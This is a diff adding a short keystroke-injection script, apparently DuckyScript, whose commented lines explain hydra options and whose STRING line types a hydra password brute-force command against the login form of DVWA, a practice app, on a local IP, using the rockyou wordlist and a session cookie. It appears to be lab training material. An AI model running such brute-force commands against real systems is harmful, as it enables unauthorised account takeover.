@@ -1,0 +1,5 @@
+REM -V verbose
+REM -l login name
+REM -P passwords
+REM -s specify port of web app running
+STRING hydra 192.168.0.2 -V -l admin -P /usr/share/wordlists/rockyou.txt http-get-form -s 121 "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:F=Username and/or password incorrect.:H=Cookie:PHPSESSID=gqauv04nf2iavibc8ejqo84gp; security low"
